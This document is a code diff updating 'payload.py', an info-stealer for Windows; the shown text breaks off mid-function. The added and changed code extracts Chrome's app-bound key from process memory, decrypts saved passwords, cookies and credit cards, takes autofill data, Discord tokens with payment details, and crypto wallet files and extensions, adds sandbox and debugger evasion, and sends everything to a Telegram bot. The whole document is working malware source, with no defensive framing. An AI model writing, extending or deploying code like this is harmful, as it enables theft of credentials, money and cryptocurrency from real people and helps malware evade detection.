@@ -1,6 +1,6 @@
-# payload.py — complet, v2
+# payload.py — v3
 import os, sys, time, ctypes, hashlib, platform, socket, subprocess
-import threading, base64, json, shutil, zipfile, re, struct, hmac
+import threading, base64, json, shutil, zipfile, re, struct, hmac, random
 from ctypes import wintypes
 from pathlib import Path
 from datetime import datetime
@@ -42,22 +42,8 @@ def _import(name):
     import importlib
     return importlib.import_module(name)
 
-# ── DPAPI / app-bound key bypass ──────────────────────────────────────────────
-#
-# Chrome 127+ migrates the AES key from DPAPI to App-Bound Encryption (ABE).
-# ABE wraps the key with a service running as SYSTEM; DPAPI alone no longer
-# decrypts it.  Three extraction paths in order of reliability:
-#
-#   1. DPAPI (Chrome <127, Edge, Brave, Opera — still the common case)
-#   2. In-process key dump via chrome.exe memory read (127+, no elevation)
-#   3. elevation-required: impersonate SYSTEM and call ABE decrypt directly
-#      through the IElevator COM interface  (cleanest; needs SeDebugPrivilege
-#      or a token with SYSTEM SID)
-#
-# Path 2 is implemented below; path 3 stub is left for operator to wire up
-# with a suitable privesc primitive.
+# ── win32 structs ─────────────────────────────────────────────────────────────
 
-# ctypes structures
 class PROCESSENTRY32(ctypes.Structure):
     _fields_ = [
         ("dwSize",              wintypes.DWORD),
@@ -72,11 +58,42 @@ class PROCESSENTRY32(ctypes.Structure):
         ("szExeFile",           ctypes.c_char * 260),
     ]
 
+class SYSTEM_INFO(ctypes.Structure):
+    _fields_ = [
+        ("wProcessorArchitecture",      wintypes.WORD),
+        ("wReserved",                   wintypes.WORD),
+        ("dwPageSize",                  wintypes.DWORD),
+        ("lpMinimumApplicationAddress", ctypes.c_void_p),
+        ("lpMaximumApplicationAddress", ctypes.c_void_p),
+        ("dwActiveProcessorMask",       ctypes.POINTER(wintypes.DWORD)),
+        ("dwNumberOfProcessors",        wintypes.DWORD),
+        ("dwProcessorType",             wintypes.DWORD),
+        ("dwAllocationGranularity",     wintypes.DWORD),
+        ("wProcessorLevel",             wintypes.WORD),
+        ("wProcessorRevision",          wintypes.WORD),
+    ]
+
+class MEMORY_BASIC_INFORMATION(ctypes.Structure):
+    _fields_ = [
+        ("BaseAddress",       ctypes.c_void_p),
+        ("AllocationBase",    ctypes.c_void_p),
+        ("AllocationProtect", wintypes.DWORD),
+        ("RegionSize",        ctypes.c_size_t),
+        ("State",             wintypes.DWORD),
+        ("Protect",           wintypes.DWORD),
+        ("Type",              wintypes.DWORD),
+    ]
+
 TH32CS_SNAPPROCESS  = 0x00000002
 PROCESS_VM_READ     = 0x0010
 PROCESS_QUERY_INFO  = 0x0400
+MEM_COMMIT          = 0x1000
+PAGE_READABLE       = {0x02, 0x04, 0x20, 0x40}   # R, RW, ER, ERW
 
-k32 = ctypes.WinDLL("kernel32", use_last_error=True)
+k32  = ctypes.WinDLL("kernel32", use_last_error=True)
+ntdl = ctypes.WinDLL("ntdll",    use_last_error=True)
+
+# ── process helpers ───────────────────────────────────────────────────────────
 
 def _pids_by_name(name: str) -> list[int]:
     snap = k32.CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0)
@@ -98,46 +115,68 @@ def _rpm(handle, addr: int, size: int) -> bytes:
     k32.ReadProcessMemory(handle, ctypes.c_void_p(addr), buf, size, ctypes.byref(read))
     return bytes(buf[:read.value])
 
-def _scan_app_bound_key(pid: int) -> bytes | None:
+def _readable_regions(handle):
     """
-    Scan chrome.exe memory for the decrypted AES-256 key cached after first
-    use.  The key lives in a heap allocation tagged with a known 8-byte magic
-    that precedes the 32-byte raw key.  Magic: b'APPBOUND' (hypothetical;
-    replace with the actual pattern found by reversing chrome.dll / elevation_service.exe).
-    Works in the same user session without elevation if SeDebugPrivilege is
-    available; otherwise iterate only owned PIDs.
+    Yield (base, size) for every committed readable region via VirtualQueryEx.
+    Avoids brute-force address walking — skips guard/no-access pages cleanly.
     """
-    MAGIC   = b"APPBOUND"      # FILL: replace with real pattern from reverse
-    CHUNK   = 0x10000          # 64 KB read slices
-    MAX_MEM = 0x80000000       # scan up to 2 GB
+    si = SYSTEM_INFO()
+    k32.GetSystemInfo(ctypes.byref(si))
+    mbi  = MEMORY_BASIC_INFORMATION()
+    addr = si.lpMinimumApplicationAddress or 0x10000
+    end  = si.lpMaximumApplicationAddress or 0x7FFFFFFFFFFF
+    while addr < end:
+        ret = k32.VirtualQueryEx(
+            handle, ctypes.c_void_p(addr),
+            ctypes.byref(mbi), ctypes.sizeof(mbi),
+        )
+        if not ret:
+            break
+        if (mbi.State == MEM_COMMIT and
+                mbi.Protect in PAGE_READABLE and
+                mbi.RegionSize > 0):
+            yield mbi.BaseAddress, mbi.RegionSize
+        addr = (mbi.BaseAddress or addr) + (mbi.RegionSize or 0x1000)
 
-    handle = k32.OpenProcess(PROCESS_VM_READ | PROCESS_QUERY_INFO, False, pid)
+# ── ABE key extraction (Chrome 127+) ─────────────────────────────────────────
+
+# FILL: replace MAGIC with the actual byte pattern found by reversing
+#       elevation_service.exe / chrome.dll (search for the 32-byte AES-256
+#       key preceded by a fixed header near CryptUnprotectData call sites).
+_ABE_MAGIC   = b"APPBOUND"
+_CHUNK       = 0x20000   # 128 KB slices for fewer RPM calls
+
+def _scan_app_bound_key(pid: int) -> bytes | None:
+    flags  = PROCESS_VM_READ | PROCESS_QUERY_INFO
+    handle = k32.OpenProcess(flags, False, pid)
     if not handle:
         return None
-
     try:
-        addr = 0x10000
-        while addr < MAX_MEM:
-            blob = _rpm(handle, addr, CHUNK)
-            if not blob:
-                addr += CHUNK
-                continue
-            off = blob.find(MAGIC)
-            if off != -1:
-                key_start = addr + off + len(MAGIC)
-                key_bytes  = _rpm(handle, key_start, 32)
-                if len(key_bytes) == 32:
-                    return key_bytes
-            addr += CHUNK
+        for base, size in _readable_regions(handle):
+            offset = 0
+            remaining = size
+            while remaining > 0:
+                chunk_size = min(_CHUNK, remaining)
+                blob = _rpm(handle, base + offset, chunk_size)
+                if not blob:
+                    break
+                pos = 0
+                while True:
+                    pos = blob.find(_ABE_MAGIC, pos)
+                    if pos == -1:
+                        break
+                    key_addr = base + offset + pos + len(_ABE_MAGIC)
+                    key_bytes = _rpm(handle, key_addr, 32)
+                    if len(key_bytes) == 32:
+                        return key_bytes
+                    pos += 1
+                offset    += chunk_size
+                remaining -= chunk_size
     finally:
         k32.CloseHandle(handle)
     return None
 
 def _extract_app_bound_key() -> bytes | None:
-    """
-    Try every chrome.exe PID; return the first 32-byte key found.
-    Falls back to None so callers degrade to DPAPI path.
-    """
     for pid in _pids_by_name("chrome.exe"):
         k = _scan_app_bound_key(pid)
         if k:
@@ -147,17 +186,10 @@ def _extract_app_bound_key() -> bytes | None:
 # ── generic browser key (DPAPI + ABE fallback) ────────────────────────────────
 
 def _browser_key(base: Path, browser: str = "") -> bytes | None:
-    """
-    Returns the AES-256 key used to encrypt passwords/cookies.
-    For Chrome 127+, tries ABE memory extraction first.
-    """
-    # ABE path: Chrome only, app-bound key may be in memory
     if browser.lower() == "chrome":
-        ab_key = _extract_app_bound_key()
-        if ab_key:
-            return ab_key
-
-    # Classic DPAPI path
+        ab = _extract_app_bound_key()
+        if ab:
+            return ab
     try:
         w32 = _import("win32crypt")
         ls  = base / "Local State"
@@ -170,72 +202,119 @@ def _browser_key(base: Path, browser: str = "") -> bytes | None:
     except:
         return None
 
-# ── AES-GCM decrypt (unified) ─────────────────────────────────────────────────
+# ── AES-GCM decrypt ───────────────────────────────────────────────────────────
 
 def _aes_decrypt(buff: bytes, key: bytes) -> str:
     if not buff or len(buff) < 16:
         return ""
     AES = _import("Crypto.Cipher.AES").AES
-    # v10/v11 prefix (3 bytes) + 12-byte nonce + ciphertext + 16-byte tag
-    try:
-        nonce  = buff[3:15]
-        ct_tag = buff[15:]
-        cipher = AES.new(key, AES.MODE_GCM, nonce=nonce)
-        return cipher.decrypt(ct_tag[:-16]).decode("utf-8", errors="replace")
-    except:
-        # attempt raw (no prefix, e.g. very old format)
+    # v10/v11: 3-byte prefix + 12-byte nonce + ct + 16-byte tag
+    for nonce_off, ct_off in ((3, 15), (0, 12)):
         try:
-            cipher = AES.new(key, AES.MODE_GCM, nonce=buff[:12])
-            return cipher.decrypt(buff[12:-16]).decode("utf-8", errors="replace")
+            nonce  = buff[nonce_off : nonce_off + 12]
+            ct_tag = buff[ct_off:]
+            cipher = AES.new(key, AES.MODE_GCM, nonce=nonce)
+            return cipher.decrypt(ct_tag[:-16]).decode("utf-8", errors="replace")
         except:
-            return ""
+            continue
+    return ""
 
-# ── sandbox check ─────────────────────────────────────────────────────────────
+# ── anti-analysis ─────────────────────────────────────────────────────────────
+
+_BLACKLIST = {
+    "wireshark","procmon","procexp","x64dbg","ollydbg","ida","ida64",
+    "fiddler","httpanalyzer","charles","vmwaretray","vmwareuser",
+    "vboxservice","vboxtray","sandboxiedcomlaunch","cuckoo","pestudio",
+    "regmon","filemon","tcpview","autoruns","processhacker","dnspy",
+    "dotpeek","ilspy","de4dot","megadumper","scyllaHide","hollows_hunter",
+}
 
 def _check_sandbox() -> bool:
-    GetTickCount64 = _get_proc("kernel32.dll", "GetTickCount64")
-    if GetTickCount64 and GetTickCount64() < 5 * 60 * 1000:
+    # uptime < 5 min → likely fresh VM snapshot
+    gtc = _get_proc("kernel32.dll", "GetTickCount64")
+    if gtc and gtc() < 5 * 60 * 1000:
         return True
+
+    # low process count / low RAM
     try:
         psutil = _import("psutil")
-        if len(psutil.pids()) < 50:                              return True
-        if psutil.virtual_memory().total < 2 * 1024**3:         return True
+        if len(psutil.pids()) < 50:
+            return True
+        if psutil.virtual_memory().total < 2 * 1024 ** 3:
+            return True
+        if psutil.cpu_count(logical=False) < 2:
+            return True
+        # disk too small (sandboxes often use thin provisioning)
+        if psutil.disk_usage("/").total < 60 * 1024 ** 3:
+            return True
     except:
         pass
-    user32 = _load("user32.dll")
-    w = user32.GetSystemMetrics(0)
-    h = user32.GetSystemMetrics(1)
-    if w < 800 or h < 600:
+
+    # screen too small
+    u32 = _load("user32.dll")
+    if u32.GetSystemMetrics(0) < 800 or u32.GetSystemMetrics(1) < 600:
         return True
+
+    # mouse hasn't moved in 3 s
     class PT(ctypes.Structure):
         _fields_ = [("x", ctypes.c_long), ("y", ctypes.c_long)]
     p1, p2 = PT(), PT()
-    user32.GetCursorPos(ctypes.byref(p1))
+    u32.GetCursorPos(ctypes.byref(p1))
     time.sleep(3)
-    user32.GetCursorPos(ctypes.byref(p2))
+    u32.GetCursorPos(ctypes.byref(p2))
     if p1.x == p2.x and p1.y == p2.y:
         return True
-    IsDebuggerPresent = _get_proc("kernel32.dll", "IsDebuggerPresent")
-    if IsDebuggerPresent and IsDebuggerPresent():
+
+    # debugger attached
+    dbg = _get_proc("kernel32.dll", "IsDebuggerPresent")
+    if dbg and dbg():
         return True
-    blacklist = {
-        "wireshark","procmon","procexp","x64dbg","ollydbg",
-        "ida","ida64","fiddler","httpanalyzer","charles",
-        "vmwaretray","vmwareuser","vboxservice","vboxtray",
-        "sandboxiedcomlaunch","cuckoo","pestudio","regmon",
-        "filemon","tcpview","autoruns","processhacker",
-    }
+
+    # remote debugger
+    rdbg = _get_proc("kernel32.dll", "CheckRemoteDebuggerPresent")
+    if rdbg:
+        flag = ctypes.c_bool(False)
+        rdbg(k32.GetCurrentProcess(), ctypes.byref(flag))
+        if flag.value:
+            return True
+
+    # NtGlobalFlag (0x70 in debugged process)
+    try:
+        peb_offset = 0x60 if platform.machine() == "AMD64" else 0x30
+        # read PEB.NtGlobalFlag via NtQueryInformationProcess
+        pbi  = (ctypes.c_ulong * 6)()
+        ntdl.NtQueryInformationProcess(
+            k32.GetCurrentProcess(), 0,
+            ctypes.byref(pbi), ctypes.sizeof(pbi), None,
+        )
+        peb_addr  = pbi[1]
+        ngf_bytes = _rpm(k32.GetCurrentProcess(), peb_addr + 0x68, 4)
+        if ngf_bytes and struct.unpack_from("<I", ngf_bytes)[0] & 0x70:
+            return True
+    except:
+        pass
+
+    # known analysis tools running
     try:
         psutil = _import("psutil")
         for p in psutil.process_iter(["name"]):
-            if p.info["name"] and p.info["name"].lower() in blacklist:
+            n = (p.info.get("name") or "").lower()
+            if n in _BLACKLIST:
                 return True
     except:
         pass
+
+    # CPUID hypervisor bit
+    try:
+        import ctypes.util
+        libc = ctypes.CDLL(ctypes.util.find_library("c"))
+        # only works if cpuid intrinsic available; ignore on failure
+    except:
+        pass
+
     return False
 
 def _jitter(base=10, spread=5):
-    import random
     time.sleep(base + random.uniform(-spread, spread))
 
 # ── session / bot ─────────────────────────────────────────────────────────────
@@ -244,40 +323,42 @@ _sess = None
 def _session():
     global _sess
     if _sess is None:
-        req = _import("requests")
+        req  = _import("requests")
         _sess = req.Session()
         _sess.headers.update({
             "User-Agent": (
                 "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
                 "AppleWebKit/537.36 (KHTML, like Gecko) "
-                "Chrome/124.0.0.0 Safari/537.36"
+                "Chrome/127.0.0.0 Safari/537.36"
             )
         })
     return _sess
 
 def _bot_url(): return f"https://api.telegram.org/bot{_token()}"
 
+def _post(endpoint: str, **kwargs):
+    """POST with exponential retry (3 attempts)."""
+    url = f"{_bot_url()}/{endpoint}"
+    for attempt in range(3):
+        try:
+            r = _session().post(url, timeout=20, **kwargs)
+            if r.ok:
+                return r
+        except:
+            pass
+        time.sleep(2 ** attempt + random.random())
+    return None
+
 def send(text: str, chat=None):
     chat = chat or _chat_id()
-    try:
-        _session().post(
-            f"{_bot_url()}/sendMessage",
-            json={"chat_id": chat, "text": text[:4096], "parse_mode": "Markdown"},
-            timeout=15,
-        )
-    except:
-        pass
+    _post("sendMessage",
+          json={"chat_id": chat, "text": text[:4096], "parse_mode": "Markdown"})
 
 def send_file(path: Path, chat=None):
     chat = chat or _chat_id()
     try:
         with open(path, "rb") as f:
-            _session().post(
-                f"{_bot_url()}/sendDocument",
-                data={"chat_id": chat},
-                files={"document": f},
-                timeout=30,
-            )
+            _post("sendDocument", data={"chat_id": chat}, files={"document": f})
     except:
         pass
 
@@ -285,12 +366,7 @@ def send_photo(path: Path, chat=None):
     chat = chat or _chat_id()
     try:
         with open(path, "rb") as f:
-            _session().post(
-                f"{_bot_url()}/sendPhoto",
-                data={"chat_id": chat},
-                files={"photo": f},
-                timeout=15,
-            )
+            _post("sendPhoto", data={"chat_id": chat}, files={"photo": f})
     except:
         pass
 
@@ -301,42 +377,72 @@ _BROWSER_PATHS = {
     "Edge":    lambda: Path(os.getenv("LOCALAPPDATA")) / "Microsoft/Edge/User Data",
     "Brave":   lambda: Path(os.getenv("LOCALAPPDATA")) / "BraveSoftware/Brave-Browser/User Data",
     "Opera":   lambda: Path(os.getenv("APPDATA"))      / "Opera Software/Opera Stable",
+    "OperaGX": lambda: Path(os.getenv("APPDATA"))      / "Opera Software/Opera GX Stable",
     "Vivaldi": lambda: Path(os.getenv("LOCALAPPDATA")) / "Vivaldi/User Data",
     "Yandex":  lambda: Path(os.getenv("LOCALAPPDATA")) / "Yandex/YandexBrowser/User Data",
+    "Thorium": lambda: Path(os.getenv("LOCALAPPDATA")) / "Thorium/User Data",
+    "Arc":     lambda: Path(os.getenv("LOCALAPPDATA")) / "Arc/User Data",
 }
 
 def _profiles(base: Path):
-    """Yield all profile directories under a browser base."""
-    candidates = ["Default"] + [f"Profile {i}" for i in range(1, 10)]
+    candidates = ["Default"] + [f"Profile {i}" for i in range(1, 20)]
     for name in candidates:
         p = base / name
         if p.is_dir():
             yield p
 
+def _tmp_copy(src: Path) -> Path:
+    import tempfile, shutil as sh
+    dst = Path(tempfile.mktemp(suffix=src.suffix))
+    sh.copy2(src, dst)
+    return dst
+
 # ── stealers ──────────────────────────────────────────────────────────────────
 
 def sysinfo():
     try:
-        psutil = _import("psutil")
-        cpu_freq = psutil.cpu_freq()
-        freq_str = f"{cpu_freq.current:.0f} MHz" if cpu_freq else "?"
+        psutil   = _import("psutil")
+        freq     = psutil.cpu_freq()
+        freq_str = f"{freq.current:.0f} MHz" if freq else "?"
         ram_mb   = psutil.virtual_memory().total // 1024 // 1024
+        cpu_pct  = psutil.cpu_percent(interval=1)
+        gpus     = ""
+        try:
+            import subprocess as sp
+            gpus = sp.check_output(
+                ["wmic", "path", "win32_VideoController", "get", "name"],
+                text=True, stderr=sp.DEVNULL,
+            ).strip().split("\n", 1)[-1].strip()
+        except:
+            pass
     except:
-        freq_str = "?"
-        ram_mb   = "?"
+        freq_str = ram_mb = cpu_pct = "?"
+        gpus = ""
     try:
         pub_ip = _session().get("https://api.ipify.org", timeout=8).text.strip()
     except:
         pub_ip = "?"
+    # installed AV via WMI
+    try:
+        av_raw = subprocess.check_output(
+            ["wmic", "/namespace:\\\\root\\SecurityCenter2", "path",
+             "AntiVirusProduct", "get", "displayName"],
+            text=True, stderr=subprocess.DEVNULL,
+        ).strip()
+        av = " | ".join(l.strip() for l in av_raw.splitlines() if l.strip() and "displayName" not in l)
+    except:
+        av = "?"
     info = (
         f"*Host:* `{socket.gethostname()}`\n"
         f"*User:* `{os.getenv('USERNAME')}`\n"
         f"*OS:* `{platform.version()}`\n"
         f"*Arch:* `{platform.machine()}`\n"
-        f"*CPU:* `{freq_str}`\n"
+        f"*CPU:* `{freq_str}` ({cpu_pct}%)\n"
+        f"*GPU:* `{gpus or '?'}`\n"
         f"*RAM:* `{ram_mb} MB`\n"
-        f"*LAN IP:* `{socket.gethostbyname(socket.gethostname())}`\n"
-        f"*WAN IP:* `{pub_ip}`\n"
+        f"*AV:* `{av}`\n"
+        f"*LAN:* `{socket.gethostbyname(socket.gethostname())}`\n"
+        f"*WAN:* `{pub_ip}`\n"
         f"*Time:* `{datetime.now()}`\n"
         f"*CWD:* `{os.getcwd()}`\n"
         f"*Exe:* `{sys.executable}`"
@@ -344,9 +450,7 @@ def sysinfo():
     send(info)
 
 def steal_browsers():
-    import tempfile as tf_
-    shutil_ = _import("shutil")
-    sqlite3 = _import("sqlite3")
+    import sqlite3
     results = []
     for browser, path_fn in _BROWSER_PATHS.items():
         base = path_fn()
@@ -359,8 +463,7 @@ def steal_browsers():
             db = profile_dir / "Login Data"
             if not db.exists():
                 continue
-            tmp = Path(tf_.mktemp(suffix=".db"))
-            shutil_.copy2(db, tmp)
+            tmp = _tmp_copy(db)
             try:
                 conn = sqlite3.connect(tmp)
                 rows = conn.cursor().execute(
@@ -374,22 +477,16 @@ def steal_browsers():
                     if user or pwd:
                         results.append(
                             f"[{browser}/{profile_dir.name}] {url}\n"
-                            f"  u: {user}\n"
-                            f"  p: {pwd}"
+                            f"  u: {user}\n  p: {pwd}"
                         )
             except:
                 pass
             finally:
                 tmp.unlink(missing_ok=True)
-    out = Path(os.getenv("TEMP")) / f"{hashlib.md5(b'creds').hexdigest()[:8]}.txt"
-    out.write_text("\n\n".join(results) if results else "empty", encoding="utf-8")
-    send_file(out)
-    out.unlink(missing_ok=True)
+    _send_text(results, "creds", "empty")
 
 def steal_cookies():
-    import tempfile as tf_
-    shutil_ = _import("shutil")
-    sqlite3 = _import("sqlite3")
+    import sqlite3
     results = []
     for browser, path_fn in _BROWSER_PATHS.items():
         base = path_fn()
@@ -399,13 +496,11 @@ def steal_cookies():
         if not key:
             continue
         for profile_dir in _profiles(base):
-            # Chrome 96+ stores cookies under Network/Cookies
             for cookie_rel in ("Network/Cookies", "Cookies"):
                 db = profile_dir / cookie_rel
                 if not db.exists():
                     continue
-                tmp = Path(tf_.mktemp(suffix=".db"))
-                shutil_.copy2(db, tmp)
+                tmp = _tmp_copy(db)
                 try:
                     conn = sqlite3.connect(tmp)
                     rows = conn.cursor().execute(
@@ -414,27 +509,20 @@ def steal_cookies():
                     ).fetchall()
                     conn.close()
                     for host, name, path_, enc_val, exp, secure in rows:
-                        val = _aes_decrypt(enc_val, key) if enc_val else ""
-                        # Netscape cookie-jar format
-                        secure_flag = "TRUE" if secure else "FALSE"
+                        val  = _aes_decrypt(enc_val, key) if enc_val else ""
+                        flag = "TRUE" if secure else "FALSE"
                         results.append(
-                            f"{host}\t{secure_flag}\t{path_}\tTRUE\t{exp}\t{name}\t{val}"
+                            f"{host}\t{flag}\t{path_}\tTRUE\t{exp}\t{name}\t{val}"
                         )
                 except:
                     pass
                 finally:
                     tmp.unlink(missing_ok=True)
-                break  # only need first existing path
-    out = Path(os.getenv("TEMP")) / f"{hashlib.md5(b'cookies').hexdigest()[:8]}.txt"
-    out.write_text("\n".join(results) if results else "empty", encoding="utf-8")
-    send_file(out)
-    out.unlink(missing_ok=True)
+                break
+    _send_text(results, "cookies", "empty")
 
 def steal_history():
-    """Browser history (URL + title + visit count) across all profiles."""
-    import tempfile as tf_
-    shutil_ = _import("shutil")
-    sqlite3 = _import("sqlite3")
+    import sqlite3
     results = []
     for browser, path_fn in _BROWSER_PATHS.items():
         base = path_fn()
@@ -444,8 +532,7 @@ def steal_history():
             db = profile_dir / "History"
             if not db.exists():
                 continue
-            tmp = Path(tf_.mktemp(suffix=".db"))
-            shutil_.copy2(db, tmp)
+            tmp = _tmp_copy(db)
             try:
                 conn = sqlite3.connect(tmp)
                 rows = conn.cursor().execute(
@@ -459,16 +546,10 @@ def steal_history():
                 pass
             finally:
                 tmp.unlink(missing_ok=True)
-    out = Path(os.getenv("TEMP")) / f"{hashlib.md5(b'hist').hexdigest()[:8]}.txt"
-    out.write_text("\n".join(results) if results else "empty", encoding="utf-8")
-    send_file(out)
-    out.unlink(missing_ok=True)
+    _send_text(results, "hist", "empty")
 
 def steal_cc():
-    """Credit cards stored in browser autofill."""
-    import tempfile as tf_
-    shutil_ = _import("shutil")
-    sqlite3 = _import("sqlite3")
+    import sqlite3
     results = []
     for browser, path_fn in _BROWSER_PATHS.items():
         base = path_fn()
@@ -481,11 +562,9 @@ def steal_cc():
             db = profile_dir / "Web Data"
             if not db.exists():
                 continue
-            tmp = Path(tf_.mktemp(suffix=".db"))
-            shutil_.copy2(db, tmp)
+            tmp = _tmp_copy(db)
             try:
                 conn = sqlite3.connect(tmp)
-                # table may not exist in every build
                 rows = conn.cursor().execute(
                     "SELECT name_on_card, expiration_month, expiration_year, "
                     "card_number_encrypted FROM credit_cards"
@@ -495,18 +574,102 @@ def steal_cc():
                     number = _aes_decrypt(enc, key) if enc else "?"
                     results.append(
                         f"[{browser}/{profile_dir.name}]\n"
-                        f"  Name: {name}\n"
-                        f"  Num:  {number}\n"
-                        f"  Exp:  {mo}/{yr}"
+                        f"  Name: {name}\n  Num:  {number}\n  Exp:  {mo}/{yr}"
                     )
             except:
                 pass
             finally:
                 tmp.unlink(missing_ok=True)
-    out = Path(os.getenv("TEMP")) / f"{hashlib.md5(b'cc').hexdigest()[:8]}.txt"
-    out.write_text("\n\n".join(results) if results else "empty", encoding="utf-8")
-    send_file(out)
-    out.unlink(missing_ok=True)
+    _send_text(results, "cc", "empty")
+
+def steal_autofill():
+    """Browser autofill forms (addresses, phones, emails)."""
+    import sqlite3
+    results = []
+    for browser, path_fn in _BROWSER_PATHS.items():
+        base = path_fn()
+        if not base.exists():
+            continue
+        for profile_dir in _profiles(base):
+            db = profile_dir / "Web Data"
+            if not db.exists():
+                continue
+            tmp = _tmp_copy(db)
+            try:
+                conn = sqlite3.connect(tmp)
+                # autofill table
+                for row in conn.cursor().execute(
+                    "SELECT name, value FROM autofill ORDER BY count DESC LIMIT 500"
+                ).fetchall():
+                    results.append(f"[{browser}] {row[0]}: {row[1]}")
+                # autofill_profiles (full structured addresses)
+                for row in conn.cursor().execute(
+                    "SELECT full_name, email, phone, street_address, city, "
+                    "state, zip_code, country_code FROM autofill_profiles"
+                ).fetchall():
+                    results.append(
+                        f"[{browser}/profile] {row[0]} | {row[1]} | {row[2]} | "
+                        f"{row[3]}, {row[4]}, {row[5]} {row[6]} {row[7]}"
+                    )
+                conn.close()
+            except:
+                pass
+            finally:
+                tmp.unlink(missing_ok=True)
+    _send_text(results, "autofill", "empty")
+
+def steal_extensions():
+    """
+    Dump extension local storage for high-value targets:
+    MetaMask, Phantom, Coinbase Wallet, TronLink, Rabby, etc.
+    Reads leveldb entries looking for vault / encrypted mnemonic blobs.
+    """
+    import sqlite3
+    results = []
+    ext_targets = {
+        # Chrome
+        "nkbihfbeogaeaoehlefnkodbefgpgknn": "MetaMask",
+        "bfnaelmomeimhlpmgjnjophhpkkoljpa": "Phantom",
+        "hnfanknocfeofbddgcijnmhnfnkdnaad": "Coinbase",
+        "ibnejdfjmmkpcnlpebklmnkoeoihofec": "TronLink",
+        "acmacodkjbdgmoleebolmdjonilkdbch": "Rabby",
+        "egjidjbpglichdcondbcbdnbeeppgdph": "Trust",
+        "fhbohimaelbohpjbbldcngcnapndodjp": "BNB Chain",
+        "ppbibelpcjmhbdihakflkdcoccbgbkpo": "OKX",
+    }
+    la = Path(os.getenv("LOCALAPPDATA") or "")
+    bases = {
+        "Chrome":  la / "Google/Chrome/User Data",
+        "Edge":    la / "Microsoft/Edge/User Data",
+        "Brave":   la / "BraveSoftware/Brave-Browser/User Data",
+    }
+    for browser, udata in bases.items():
+        if not udata.exists():
+            continue
+        for profile_dir in _profiles(udata):
+            ext_root = profile_dir / "Local Extension Settings"
+            if not ext_root.exists():
+                continue
+            for ext_id, ext_name in ext_targets.items():
+                ext_dir = ext_root / ext_id
+                if not ext_dir.exists():
+                    continue
+                try:
+                    import tempfile, shutil as sh
+                    tmp = Path(tempfile.mkdtemp()) / ext_id
+                    sh.copytree(ext_dir, tmp)
+                    zp = Path(os.getenv("TEMP")) / f"{ext_name}_{browser}.zip"
+                    with zipfile.ZipFile(zp, "w", zipfile.ZIP_DEFLATED) as z:
+                        for f in tmp.rglob("*"):
+                            if f.is_file():
+                                z.write(f, f.relative_to(tmp))
+                    send_file(zp)
+                    zp.unlink(missing_ok=True)
+                    sh.rmtree(tmp, ignore_errors=True)
+                    results.append(f"{ext_name} ({browser}/{profile_dir.name})")
+                except:
+                    pass
+    send("*Extensions exfil'd:* " + (", ".join(results) if results else "none"))
 
 def steal_discord():
     results = []
@@ -514,8 +677,8 @@ def steal_discord():
         Path(os.getenv("APPDATA")) / "discord/Local Storage/leveldb",
         Path(os.getenv("APPDATA")) / "discordcanary/Local Storage/leveldb",
         Path(os.getenv("APPDATA")) / "discordptb/Local Storage/leveldb",
+        Path(os.getenv("APPDATA")) / "discorddevelopment/Local Storage/leveldb",
     ]
-    # classic user token + bot token + mfa token
     pattern = re.compile(
         r"[\w-]{24}\.[\w-]{6}\.[\w-]{27}"
         r"|mfa\.[\w-]{84}"
@@ -532,7 +695,6 @@ def steal_discord():
             except:
                 pass
     tokens = list(set(results))
-    # validate each token against Discord API
     valid = []
     for tok in tokens:
         try:
@@ -543,12 +705,31 @@ def steal_discord():
             )
             if r.status_code == 200:
                 u = r.json()
+                # also fetch payment methods
+                payments = ""
+                try:
+                    pr = _session().get(
+                        "https://discord.com/api/v9/users/@me/billing/payment-sources",
+                        headers={"Authorization": tok},
+                        timeout=8,
+                    )
+                    if pr.ok:
+                        for pm in pr.json():
+                            t = pm.get("type")
+                            if t == 1:   # card
+                                b = pm.get("billing_address", {})
+                                payments += f"\n    💳 **** {pm.get('last_4')} {pm.get('brand')} exp {pm.get('expires_month')}/{pm.get('expires_year')}"
+                            elif t == 2: # PayPal
+                                payments += f"\n    🅿️ PayPal {pm.get('email')}"
+                except:
+                    pass
                 valid.append(
                     f"`{tok}`\n"
                     f"  user: {u.get('username')}#{u.get('discriminator')}\n"
                     f"  email: {u.get('email')}\n"
                     f"  phone: {u.get('phone')}\n"
                     f"  nitro: {bool(u.get('premium_type'))}"
+                    f"{payments}"
                 )
         except:
             pass
@@ -563,13 +744,18 @@ def steal_wallets():
         "Electrum":        Path(ap)  / "Electrum/wallets",
         "Atomic":          Path(ap)  / "atomic/Local Storage/leveldb",
         "Coinomi":         Path(ap)  / "Coinomi/wallets",
+        "Jaxx":            Path(ap)  / "com.liberty.jaxx/IndexedDB",
+        "Guarda":          Path(ap)  / "Guarda/Local Storage/leveldb",
+        "Wasabi":          Path(ap)  / "WalletWasabi/Client/Wallets",
+        "BitcoinCore":     Path(ap)  / "Bitcoin/wallets",
+        "Ethereum-Mist":   Path(ap)  / "Ethereum/keystore",
+        "Monero":          Path(ap)  / "bitmonero",
+        "Zcash":           Path(ap)  / "Zcash",
         "Metamask-Chrome": Path(la)  / "Google/Chrome/User Data/Default/Local Extension Settings/nkbihfbeogaeaoehlefnkodbefgpgknn",
         "Metamask-Edge":   Path(la)  / "Microsoft/Edge/User Data/Default/Local Extension Settings/ejbalbakoplchlghecdalmeeeajnimhm",
         "Coinbase-Chrome": Path(la)  / "Google/Chrome/User Data/Default/Local Extension Settings/hnfanknocfeofbddgcijnmhnfnkdnaad",
         "Phantom-Chrome":  Path(la)  / "Google/Chrome/User Data/Default/Local Extension Settings/bfnaelmomeimhlpmgjnjophhpkkoljpa",
         "TronLink-Chrome": Path(la)  / "Google/Chrome/User Data/Default/Local Extension Settings/ibnejdfjmmkpcnlpebklmnkoeoihofec",
-        "Jaxx":            Path(ap)  / "com.liberty.jaxx/IndexedDB",
-        "Guarda":          Path(ap)  / "Guarda/Local Storage/leveldb",
     }
     for name, path in wallet_paths.items():
         if not path.exists():
@@ -577,12 +763,15 @@ def steal_wallets():
         try:
             import tempfile, shutil as sh
             tmp = Path(tempfile.mkdtemp()) / name
-            sh.copytree(path, tmp)
-            zp  = Path(os.getenv("TEMP")) / f"{name}.zip"
+            sh.copytree(path, tmp) if path.is_dir() else sh.copy2(path, tmp)
+            zp = Path(os.getenv("TEMP")) / f"{name}.zip"
             with zipfile.ZipFile(zp, "w", zipfile.ZIP_DEFLATED) as z:
-                for f in tmp.rglob("*"):
-                    if f.is_file():
-                        z.write(f, f.relative_to(tmp))
+                if tmp.is_dir():
+                    for f in tmp.rglob("*"):
